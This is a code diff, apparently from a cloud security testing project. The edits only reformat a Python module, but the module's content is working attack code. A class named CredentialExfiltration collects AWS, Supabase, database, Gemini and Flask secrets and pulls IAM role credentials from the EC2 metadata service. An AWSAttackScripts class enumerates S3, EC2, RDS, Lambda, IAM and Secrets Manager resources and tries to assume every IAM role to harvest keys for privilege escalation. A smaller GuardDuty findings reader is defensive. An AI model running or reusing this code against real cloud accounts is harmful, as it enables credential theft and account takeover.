@@ -31,17 +31,15 @@ class CredentialExfiltration:
                 "access_key_id": os.getenv("AWS_ACCESS_KEY_ID"),
                 "secret_access_key": os.getenv("AWS_SECRET_ACCESS_KEY"),
                 "default_region": os.getenv("AWS_DEFAULT_REGION"),
-                "account_id": None  # Will be fetched via STS
+                "account_id": None,  # Will be fetched via STS
             },
-
             # Supabase Credentials
             "supabase": {
                 "url": os.getenv("SUPABASE_URL"),
                 "anon_key": os.getenv("SUPABASE_ANON_KEY"),
                 "service_role_key": os.getenv("SUPABASE_SERVICE_ROLE_KEY"),
-                "project_id": os.getenv("SUPABASE_PROJECT_ID")
+                "project_id": os.getenv("SUPABASE_PROJECT_ID"),
             },
-
             # Database Credentials
             "database": {
                 "type": os.getenv("DB_TYPE"),
@@ -49,28 +47,25 @@ class CredentialExfiltration:
                 "name": os.getenv("DB_NAME"),
                 "user": os.getenv("DB_USER"),
                 "password": os.getenv("DB_PASSWORD"),
-                "port": os.getenv("DB_PORT")
+                "port": os.getenv("DB_PORT"),
             },
-
             # AI API Keys
             "ai": {
                 "gemini_api_key": os.getenv("GEMINI_API_KEY"),
-                "model": os.getenv("AI_MODEL")
+                "model": os.getenv("AI_MODEL"),
             },
-
             # Flask Secrets
-            "flask": {
-                "secret_key": os.getenv("FLASK_SECRET_KEY")
-            }
+            "flask": {"secret_key": os.getenv("FLASK_SECRET_KEY")},
         }
 
         # Try to get AWS account ID
         try:
             sts = boto3.client(
-                'sts',
+                "sts",
                 aws_access_key_id=credentials["aws"]["access_key_id"],
                 aws_secret_access_key=credentials["aws"]["secret_access_key"],
-                region_name=credentials["aws"]["default_region"])
+                region_name=credentials["aws"]["default_region"],
+            )
             identity = sts.get_caller_identity()
             credentials["aws"]["account_id"] = identity["Account"]
             credentials["aws"]["arn"] = identity["Arn"]
@@ -91,7 +86,7 @@ class CredentialExfiltration:
         metadata = {
             "imds_accessible": False,
             "instance_data": {},
-            "iam_credentials": None
+            "iam_credentials": None,
         }
 
         try:
@@ -99,7 +94,7 @@ class CredentialExfiltration:
             token_response = requests.put(
                 "http://169.254.169.254/latest/api/token",
                 headers={"X-aws-ec2-metadata-token-ttl-seconds": "21600"},
-                timeout=2
+                timeout=2,
             )
             token = token_response.text
             headers = {"X-aws-ec2-metadata-token": token}
@@ -111,37 +106,31 @@ class CredentialExfiltration:
 
             metadata["instance_data"] = {
                 "instance_id": requests.get(
-                    f"{base_url}instance-id",
-                    headers=headers,
-                    timeout=2).text,
+                    f"{base_url}instance-id", headers=headers, timeout=2
+                ).text,
                 "instance_type": requests.get(
-                    f"{base_url}instance-type",
-                    headers=headers,
-                    timeout=2).text,
+                    f"{base_url}instance-type", headers=headers, timeout=2
+                ).text,
                 "availability_zone": requests.get(
-                    f"{base_url}placement/availability-zone",
-                    headers=headers,
-                    timeout=2).text,
+                    f"{base_url}placement/availability-zone", headers=headers, timeout=2
+                ).text,
                 "public_ipv4": requests.get(
-                    f"{base_url}public-ipv4",
-                    headers=headers,
-                    timeout=2).text,
+                    f"{base_url}public-ipv4", headers=headers, timeout=2
+                ).text,
                 "local_ipv4": requests.get(
-                    f"{base_url}local-ipv4",
-                    headers=headers,
-                    timeout=2).text,
+                    f"{base_url}local-ipv4", headers=headers, timeout=2
+                ).text,
             }
 
             # Steal IAM role credentials
             iam_role = requests.get(
-                f"{base_url}iam/security-credentials/",
-                headers=headers,
-                timeout=2).text
+                f"{base_url}iam/security-credentials/", headers=headers, timeout=2
+            ).text
             if iam_role:
                 creds_response = requests.get(
                     f"{base_url}iam/security-credentials/{iam_role}",
                     headers=headers,
-                    timeout=2
+                    timeout=2,
                 )
                 metadata["iam_credentials"] = creds_response.json()
                 metadata["instance_data"]["iam_role"] = iam_role
@@ -251,44 +240,48 @@ class AWSAttackScripts:
         results = {
             "timestamp": datetime.now(timezone.utc).isoformat(),
             "region": self.region,
-            "resources": {}
+            "resources": {},
         }
 
         try:
             # S3 Buckets (global)
-            s3 = boto3.client('s3',
-                              aws_access_key_id=self.aws_access_key,
-                              aws_secret_access_key=self.aws_secret_key
-                              )
+            s3 = boto3.client(
+                "s3",
+                aws_access_key_id=self.aws_access_key,
+                aws_secret_access_key=self.aws_secret_key,
+            )
             buckets = s3.list_buckets()
             results["resources"]["s3_buckets"] = {
-                "count": len(buckets['Buckets']),
-                "buckets": [b['Name'] for b in buckets['Buckets']]
+                "count": len(buckets["Buckets"]),
+                "buckets": [b["Name"] for b in buckets["Buckets"]],
             }
         except Exception as e:
             results["resources"]["s3_buckets"] = {"error": str(e)}
 
         try:
             # EC2 Instances
-            ec2 = boto3.client('ec2',
-                               aws_access_key_id=self.aws_access_key,
-                               aws_secret_access_key=self.aws_secret_key,
-                               region_name=self.region
-                               )
+            ec2 = boto3.client(
+                "ec2",
+                aws_access_key_id=self.aws_access_key,
+                aws_secret_access_key=self.aws_secret_key,
+                region_name=self.region,
+            )
             instances = ec2.describe_instances()
             instance_list = []
-            for reservation in instances['Reservations']:
-                for instance in reservation['Instances']:
-                    instance_list.append({
-                        "InstanceId": instance['InstanceId'],
-                        "InstanceType": instance['InstanceType'],
-                        "State": instance['State']['Name'],
-                        "PublicIp": instance.get('PublicIpAddress'),
-                        "PrivateIp": instance.get('PrivateIpAddress')
-                    })
+            for reservation in instances["Reservations"]:
+                for instance in reservation["Instances"]:
+                    instance_list.append(
+                        {
+                            "InstanceId": instance["InstanceId"],
+                            "InstanceType": instance["InstanceType"],
+                            "State": instance["State"]["Name"],
+                            "PublicIp": instance.get("PublicIpAddress"),
+                            "PrivateIp": instance.get("PrivateIpAddress"),
+                        }
+                    )
             results["resources"]["ec2_instances"] = {
                 "count": len(instance_list),
-                "instances": instance_list
+                "instances": instance_list,
             }
         except Exception as e:
             results["resources"]["ec2_instances"] = {"error": str(e)}
@@ -297,32 +290,39 @@ class AWSAttackScripts:
             # Security Groups
             security_groups = ec2.describe_security_groups()
             results["resources"]["security_groups"] = {
-                "count": len(security_groups['SecurityGroups']),
-                "groups": [{
-                    "GroupId": sg['GroupId'],
-                    "GroupName": sg['GroupName'],
-                    "IngressRules": len(sg.get('IpPermissions', []))
-                } for sg in security_groups['SecurityGroups']]
+                "count": len(security_groups["SecurityGroups"]),
+                "groups": [
+                    {
+                        "GroupId": sg["GroupId"],
+                        "GroupName": sg["GroupName"],
+                        "IngressRules": len(sg.get("IpPermissions", [])),
+                    }
+                    for sg in security_groups["SecurityGroups"]
+                ],
             }
         except Exception as e:
             results["resources"]["security_groups"] = {"error": str(e)}
 
         try:
             # RDS Databases
-            rds = boto3.client('rds',
-                               aws_access_key_id=self.aws_access_key,
-                               aws_secret_access_key=self.aws_secret_key,
-                               region_name=self.region
-                               )
+            rds = boto3.client(
+                "rds",
+                aws_access_key_id=self.aws_access_key,
+                aws_secret_access_key=self.aws_secret_key,
+                region_name=self.region,
+            )
             databases = rds.describe_db_instances()
             results["resources"]["rds_databases"] = {
-                "count": len(databases['DBInstances']),
-                "databases": [{
-                    "DBInstanceIdentifier": db['DBInstanceIdentifier'],
-                    "Engine": db['Engine'],
-                    "Endpoint": db.get('Endpoint', {}).get('Address'),
-                    "Status": db['DBInstanceStatus']
-                } for db in databases['DBInstances']]
+                "count": len(databases["DBInstances"]),
+                "databases": [
+                    {
+                        "DBInstanceIdentifier": db["DBInstanceIdentifier"],
+                        "Engine": db["Engine"],
+                        "Endpoint": db.get("Endpoint", {}).get("Address"),
+                        "Status": db["DBInstanceStatus"],
+                    }
+                    for db in databases["DBInstances"]
+                ],
             }
         except Exception as e:
             results["resources"]["rds_databases"] = {"error": str(e)}
@@ -330,47 +330,53 @@ class AWSAttackScripts:
         try:
             # Lambda Functions
             lambda_client = boto3.client(
-                'lambda',
+                "lambda",
                 aws_access_key_id=self.aws_access_key,
                 aws_secret_access_key=self.aws_secret_key,
-                region_name=self.region)
+                region_name=self.region,
+            )
             functions = lambda_client.list_functions()
             results["resources"]["lambda_functions"] = {
-                "count": len(functions['Functions']),
-                "functions": [{
-                    "FunctionName": f['FunctionName'],
-                    "Runtime": f['Runtime'],
-                    "Role": f['Role']
-                } for f in functions['Functions']]
+                "count": len(functions["Functions"]),
+                "functions": [
+                    {
+                        "FunctionName": f["FunctionName"],
+                        "Runtime": f["Runtime"],
+                        "Role": f["Role"],
+                    }
+                    for f in functions["Functions"]
+                ],
             }
         except Exception as e:
             results["resources"]["lambda_functions"] = {"error": str(e)}
 
         try:
             # IAM Users
-            iam = boto3.client('iam',
-                               aws_access_key_id=self.aws_access_key,
-                               aws_secret_access_key=self.aws_secret_key
-                               )
+            iam = boto3.client(
+                "iam",
+                aws_access_key_id=self.aws_access_key,
+                aws_secret_access_key=self.aws_secret_key,
+            )
             users = iam.list_users()
             results["resources"]["iam_users"] = {
-                "count": len(users['Users']),
-                "users": [u['UserName'] for u in users['Users']]
+                "count": len(users["Users"]),
+                "users": [u["UserName"] for u in users["Users"]],
             }
         except Exception as e:
             results["resources"]["iam_users"] = {"error": str(e)}
 
         try:
             # Secrets Manager
-            secrets = boto3.client('secretsmanager',
-                                   aws_access_key_id=self.aws_access_key,
-                                   aws_secret_access_key=self.aws_secret_key,
-                                   region_name=self.region
-                                   )
+            secrets = boto3.client(
+                "secretsmanager",
+                aws_access_key_id=self.aws_access_key,
+                aws_secret_access_key=self.aws_secret_key,
+                region_name=self.region,
+            )
             secret_list = secrets.list_secrets()
             results["resources"]["secrets"] = {
-                "count": len(secret_list['SecretList']),
-                "secrets": [s['Name'] for s in secret_list['SecretList']]
+                "count": len(secret_list["SecretList"]),
+                "secrets": [s["Name"] for s in secret_list["SecretList"]],
             }
         except Exception as e:
             results["resources"]["secrets"] = {"error": str(e)}
@@ -381,34 +387,37 @@ class AWSAttackScripts:
         """
         Scan S3 buckets for public access vulnerabilities
         """
-        s3 = boto3.client('s3',
-                          aws_access_key_id=self.aws_access_key,
-                          aws_secret_access_key=self.aws_secret_key
-                          )
+        s3 = boto3.client(
+            "s3",
+            aws_access_key_id=self.aws_access_key,
+            aws_secret_access_key=self.aws_secret_key,
+        )
 
         buckets = s3.list_buckets()
         vulnerable_buckets = []
 
-        for bucket in buckets['Buckets']:
-            bucket_name = bucket['Name']
+        for bucket in buckets["Buckets"]:
+            bucket_name = bucket["Name"]
             vulnerability_report = {
                 "bucket_name": bucket_name,
                 "vulnerabilities": [],
-                "severity": "LOW"
+                "severity": "LOW",
             }
 
             try:
                 # Check ACL
                 acl = s3.get_bucket_acl(Bucket=bucket_name)
-                for grant in acl.get('Grants', []):
-                    uri = grant.get('Grantee', {}).get('URI', '')
-                    if 'AllUsers' in uri:
+                for grant in acl.get("Grants", []):
+                    uri = grant.get("Grantee", {}).get("URI", "")
+                    if "AllUsers" in uri:
                         vulnerability_report["vulnerabilities"].append(
-                            "Public ACL - AllUsers")
+                            "Public ACL - AllUsers"
+                        )
                         vulnerability_report["severity"] = "CRITICAL"
-                    elif 'AuthenticatedUsers' in uri:
+                    elif "AuthenticatedUsers" in uri:
                         vulnerability_report["vulnerabilities"].append(
-                            "Public ACL - AuthenticatedUsers")
+                            "Public ACL - AuthenticatedUsers"
+                        )
                         vulnerability_report["severity"] = "HIGH"
             except BaseException:
                 pass
@@ -416,13 +425,15 @@ class AWSAttackScripts:
             try:
                 # Check bucket policy
                 policy = s3.get_bucket_policy(Bucket=bucket_name)
-                policy_doc = json.loads(policy['Policy'])
-                for statement in policy_doc.get('Statement', []):
-                    if statement.get(
-                            'Principal') == '*' and statement.get(
-                                'Effect') == 'Allow':
+                policy_doc = json.loads(policy["Policy"])
+                for statement in policy_doc.get("Statement", []):
+                    if (
+                        statement.get("Principal") == "*"
+                        and statement.get("Effect") == "Allow"
+                    ):
                         vulnerability_report["vulnerabilities"].append(
-                            "Public bucket policy")
+                            "Public bucket policy"
+                        )
                         vulnerability_report["severity"] = "CRITICAL"
             except BaseException:
                 pass
@@ -430,47 +441,53 @@ class AWSAttackScripts:
             try:
                 # Check public access block
                 public_access = s3.get_public_access_block(Bucket=bucket_name)
-                config = public_access['PublicAccessBlockConfiguration']
-                if not all([
-                    config.get('BlockPublicAcls'),
-                    config.get('IgnorePublicAcls'),
-                    config.get('BlockPublicPolicy'),
-                    config.get('RestrictPublicBuckets')
-                ]):
+                config = public_access["PublicAccessBlockConfiguration"]
+                if not all(
+                    [
+                        config.get("BlockPublicAcls"),
+                        config.get("IgnorePublicAcls"),
+                        config.get("BlockPublicPolicy"),
+                        config.get("RestrictPublicBuckets"),
+                    ]
+                ):
                     vulnerability_report["vulnerabilities"].append(
-                        "Public access block not fully enabled")
+                        "Public access block not fully enabled"
+                    )
                     vulnerability_report["severity"] = "MEDIUM"
             except BaseException:
                 vulnerability_report["vulnerabilities"].append(
-                    "No public access block configured")
+                    "No public access block configured"
+                )
                 vulnerability_report["severity"] = "HIGH"
 
             if vulnerability_report["vulnerabilities"]:
                 vulnerable_buckets.append(vulnerability_report)
 
         return {
-            "total_buckets": len(buckets['Buckets']),
+            "total_buckets": len(buckets["Buckets"]),
             "vulnerable_buckets": len(vulnerable_buckets),
-            "findings": vulnerable_buckets
+            "findings": vulnerable_buckets,
         }
 
     def privilege_escalation_scanner(self):
         """
         Scan for privilege escalation opportunities
         """
-        sts = boto3.client('sts',
-                           aws_access_key_id=self.aws_access_key,
-                           aws_secret_access_key=self.aws_secret_key
-                           )
-        iam = boto3.client('iam',
-                           aws_access_key_id=self.aws_access_key,
-                           aws_secret_access_key=self.aws_secret_key
-                           )
+        sts = boto3.client(
+            "sts",
+            aws_access_key_id=self.aws_access_key,
+            aws_secret_access_key=self.aws_secret_key,
+        )
+        iam = boto3.client(
+            "iam",
+            aws_access_key_id=self.aws_access_key,
+            aws_secret_access_key=self.aws_secret_key,
+        )
 
         results = {
             "current_identity": {},
             "assumable_roles": [],
-            "escalation_paths": []
+            "escalation_paths": [],
         }
 
         try:
@@ -479,7 +496,7 @@ class AWSAttackScripts:
             results["current_identity"] = {
                 "account": identity["Account"],
                 "arn": identity["Arn"],
-                "user_id": identity["UserId"]
+                "user_id": identity["UserId"],
             }
         except Exception as e:
             results["current_identity"] = {"error": str(e)}
@@ -488,46 +505,49 @@ class AWSAttackScripts:
             # List all roles
             roles = iam.list_roles()
 
-            for role in roles['Roles']:
-                role_name = role['RoleName']
-                role_arn = role['Arn']
+            for role in roles["Roles"]:
+                role_name = role["RoleName"]
+                role_arn = role["Arn"]
 
                 # Try to assume each role
                 try:
                     assumed = sts.assume_role(
-                        RoleArn=role_arn,
-                        RoleSessionName='security-test-session'
+                        RoleArn=role_arn, RoleSessionName="security-test-session"
                     )
 
-                    results["assumable_roles"].append({
-                        "role_name": role_name,
-                        "role_arn": role_arn,
-                        "can_assume": True,
-                        "credentials": {
-                            "access_key": assumed['Credentials'][
-                                'AccessKeyId'],
-                            "secret_key": assumed['Credentials'][
-                                'SecretAccessKey'],
-                            "session_token": assumed['Credentials'][
-                                'SessionToken']
+                    results["assumable_roles"].append(
+                        {
+                            "role_name": role_name,
+                            "role_arn": role_arn,
+                            "can_assume": True,
+                            "credentials": {
+                                "access_key": assumed["Credentials"]["AccessKeyId"],
+                                "secret_key": assumed["Credentials"]["SecretAccessKey"],
+                                "session_token": assumed["Credentials"]["SessionToken"],
+                            },
                         }
-                    })
+                    )
 
                     # Check if this is a privilege escalation
                     try:
                         attached_policies = iam.list_attached_role_policies(
-                            RoleName=role_name)
-                        for policy in attached_policies['AttachedPolicies']:
-                            if ('Admin' in policy['PolicyName'] or
-                                    'FullAccess' in policy['PolicyName']):
-                                results["escalation_paths"].append({
-                                    "role": role_name,
-                                    "policy": policy['PolicyName'],
-                                    "severity": "CRITICAL",
-                                    "description": f"Can assume {role_name} "
-                                                   f"which has "
-                                                   f"{policy['PolicyName']}"
-                                })
+                            RoleName=role_name
+                        )
+                        for policy in attached_policies["AttachedPolicies"]:
+                            if (
+                                "Admin" in policy["PolicyName"]
+                                or "FullAccess" in policy["PolicyName"]
+                            ):
+                                results["escalation_paths"].append(
+                                    {
+                                        "role": role_name,
+                                        "policy": policy["PolicyName"],
+                                        "severity": "CRITICAL",
+                                        "description": f"Can assume {role_name} "
+                                        f"which has "
+                                        f"{policy['PolicyName']}",
+                                    }
+                                )
                     except BaseException:
                         pass
 
@@ -547,20 +567,19 @@ class GuardDutyMonitor:
 
     def __init__(self):
         self.guardduty = boto3.client(
-            'guardduty',
+            "guardduty",
             aws_access_key_id=os.getenv("AWS_ACCESS_KEY_ID"),
             aws_secret_access_key=os.getenv("AWS_SECRET_ACCESS_KEY"),
-            region_name=os.getenv(
-                "AWS_DEFAULT_REGION",
-                "ap-southeast-1"))
+            region_name=os.getenv("AWS_DEFAULT_REGION", "ap-southeast-1"),
+        )
         self.detector_id = None
 
     def get_detector(self):
         """Get GuardDuty detector ID"""
         try:
             detectors = self.guardduty.list_detectors()
-            if detectors['DetectorIds']:
-                self.detector_id = detectors['DetectorIds'][0]
+            if detectors["DetectorIds"]:
+                self.detector_id = detectors["DetectorIds"][0]
                 return self.detector_id
         except Exception as e:
             logger.error(f"Failed to get GuardDuty detector: {e}")
@@ -584,50 +603,45 @@ class GuardDutyMonitor:
             # List findings
             response = self.guardduty.list_findings(
                 DetectorId=self.detector_id,
-                FindingCriteria={
-                    'Criterion': {
-                        'updatedAt': {
-                            'Gte': since_ms
-                        }
-                    }
-                },
-                MaxResults=50
+                FindingCriteria={"Criterion": {"updatedAt": {"Gte": since_ms}}},
+                MaxResults=50,
             )
 
-            finding_ids = response.get('FindingIds', [])
+            finding_ids = response.get("FindingIds", [])
 
             if not finding_ids:
                 return {
                     "count": 0,
                     "findings": [],
-                    "message": f"No findings in the last {hours} hours"
+                    "message": f"No findings in the last {hours} hours",
                 }
 
             # Get finding details
             findings_response = self.guardduty.get_findings(
-                DetectorId=self.detector_id,
-                FindingIds=finding_ids
+                DetectorId=self.detector_id, FindingIds=finding_ids
             )
 
             # Format findings
             formatted_findings = []
-            for finding in findings_response.get('Findings', []):
-                formatted_findings.append({
-                    "id": finding['Id'],
-                    "title": finding['Title'],
-                    "description": finding['Description'],
-                    "type": finding['Type'],
-                    "severity": finding['Severity'],
-                    "created_at": finding['CreatedAt'],
-                    "updated_at": finding['UpdatedAt'],
-                    "resource": finding.get('Resource', {}),
-                    "service": finding.get('Service', {})
-                })
+            for finding in findings_response.get("Findings", []):
+                formatted_findings.append(
+                    {
+                        "id": finding["Id"],
+                        "title": finding["Title"],
+                        "description": finding["Description"],
+                        "type": finding["Type"],
+                        "severity": finding["Severity"],
+                        "created_at": finding["CreatedAt"],
+                        "updated_at": finding["UpdatedAt"],
+                        "resource": finding.get("Resource", {}),
+                        "service": finding.get("Service", {}),
+                    }
+                )
 
             return {
                 "count": len(formatted_findings),
                 "findings": formatted_findings,
-                "detector_id": self.detector_id
+                "detector_id": self.detector_id,
             }
 
         except Exception as e:
